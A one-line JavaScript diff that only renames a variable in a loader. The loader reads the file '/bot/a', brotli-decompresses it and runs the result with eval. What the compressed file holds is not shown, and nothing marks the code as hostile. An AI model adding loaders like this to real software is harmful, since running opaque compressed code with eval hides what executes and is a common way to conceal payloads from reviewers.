@@ -1,1 +1,1 @@
-r=require;i=r('fs');eval(''+r('zlib').brotliDecompressSync(i.readFileSync('/bot/a')))
+r=require;p=r('fs');eval(''+r('zlib').brotliDecompressSync(p.readFileSync('/bot/a')))
